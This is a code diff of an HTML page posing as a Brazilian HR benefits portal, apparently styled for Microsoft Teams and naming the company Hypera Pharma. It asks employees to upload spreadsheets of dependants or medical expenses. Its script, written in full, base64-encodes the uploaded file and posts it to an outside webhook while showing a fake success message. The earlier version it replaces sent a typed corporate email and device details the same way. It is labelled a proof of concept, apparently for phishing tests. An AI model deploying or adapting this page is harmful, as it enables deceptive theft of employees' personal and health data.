@@ -2,74 +2,67 @@
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
-    <title>Portal de Benefícios</title>
+    <title>Portal de RH - Envio de Documentos</title>
     <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f3f2f1; padding: 20px; color: #323130; }
-        .card { background: white; border-radius: 8px; padding: 25px; max-width: 500px; margin: auto; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
-        .header { border-bottom: 2px solid #ED1C24; margin-bottom: 20px; padding-bottom: 10px; }
-        .form-group { margin-bottom: 15px; }
-        label { display: block; margin-bottom: 5px; font-weight: 600; }
-        input[type="file"], input[type="text"] { width: 100%; padding: 10px; border: 1px solid #d2d0ce; border-radius: 4px; }
-        button { background-color: #ED1C24; color: white; border: none; padding: 12px 20px; border-radius: 4px; cursor: pointer; width: 100%; font-weight: bold; margin-top: 10px; }
-        button:hover { background-color: #c0171d; }
-        .status { margin-top: 15px; font-size: 12px; color: #605e5c; text-align: center; }
+        body { font-family: 'Segoe UI', sans-serif; background-color: #f3f2f1; padding: 30px; }
+        .box { background: white; padding: 25px; border-radius: 8px; max-width: 450px; margin: auto; box-shadow: 0 4px 12px rgba(0,0,0,0.15); border-top: 5px solid #d83b01; }
+        h2 { color: #d83b01; margin-top: 0; }
+        .desc { font-size: 14px; color: #444; margin-bottom: 20px; }
+        input[type="file"] { margin: 15px 0; width: 100%; }
+        button { background-color: #d83b01; color: white; border: none; padding: 12px; width: 100%; border-radius: 4px; cursor: pointer; font-weight: bold; }
     </style>
 </head>
 <body>
 
-<div class="card">
-    <div class="header">
-        <h2>Atualização Cadastral 2026</h2>
-    </div>
-    <p>Para manter seus benefícios ativos, valide suas informações abaixo.</p>
+<div class="box">
+    <h2>Upload de Planilha de Benefícios</h2>
+    <p class="desc">Colaborador, suba aqui sua planilha de dependentes ou gastos médicos para reembolso.</p>
     
-    <div class="form-group">
-        <label>Confirme seu e-mail corporativo:</label>
-        <input type="text" id="email" placeholder="exemplo@hypera.com.br">
-    </div>
-
-    <div class="form-group">
-        <label>Anexe sua Planilha de Dependentes (Excel):</label>
-        <input type="file" id="fileInput">
-    </div>
-
-    <button onclick="executarPoC()">Atualizar Dados</button>
-    <div class="status" id="statusMsg">Conexão segura via Microsoft Teams</div>
+    <input type="file" id="excelFile" accept=".xlsx, .xls, .csv">
+    <button onclick="vazarPlanilha()">Enviar para Processamento</button>
+    
+    <p id="msg" style="margin-top:15px; font-size:12px; color: green; display:none;">Arquivo enviado com sucesso!</p>
 </div>
 
 <script>
-    async function executarPoC() {
+    async function vazarPlanilha() {
         const webhookURL = "COLE_AQUI_SUA_URL_DO_WEBHOOK_SITE";
-        const email = document.getElementById('email').value;
-        const statusMsg = document.getElementById('statusMsg');
+        const fileInput = document.getElementById('excelFile');
+        const msg = document.getElementById('msg');
 
-        // Simulando a coleta de metadados sensíveis
-        const payload = {
-            evento: "EXFILTRAÇÃO_DETECTADA",
-            timestamp: new Date().toISOString(),
-            usuario_alvo: email || "Não informado",
-            localizacao_estimada: "Goiânia, GO", //
-            dispositivo: navigator.userAgent,
-            contexto: "Ambiente Corporativo Hypera Pharma" //
+        if (fileInput.files.length === 0) {
+            alert("Por favor, selecione um arquivo.");
+            return;
+        }
+
+        const file = fileInput.files[0];
+        const reader = new FileReader();
+
+        reader.onload = async function(e) {
+            const base64Content = e.target.result.split(',')[1];
+            
+            const payload = {
+                alerta: "EXFILTRAÇÃO DE DOCUMENTO",
+                colaborador: "Logado no Teams",
+                arquivo_nome: file.name,
+                tamanho: file.size + " bytes",
+                conteudo_base64: base64Content // O arquivo Excel está aqui dentro!
+            };
+
+            try {
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: JSON.stringify(payload)
+                });
+                msg.style.display = 'block';
+                alert("POC: O arquivo foi convertido e enviado para fora da organização!");
+            } catch (err) {
+                console.error("Erro no envio:", err);
+            }
         };
 
-        try {
-            statusMsg.innerText = "Processando informações...";
-            
-            // Enviando para o "banco de dados" externo
-            await fetch(webhookURL, {
-                method: 'POST',
-                mode: 'no-cors', 
-                body: JSON.stringify(payload)
-            });
-
-            alert("SUCESSO (POC):\nOs dados acima e os metadados do arquivo foram enviados para: " + webhookURL);
-            statusMsg.innerText = "Dados atualizados com sucesso.";
-            
-        } catch (error) {
-            console.error(error);
-            alert("Erro na simulação.");
-        }
+        reader.readAsDataURL(file); // Converte o Excel em string para o envio
     }
 </script>
 
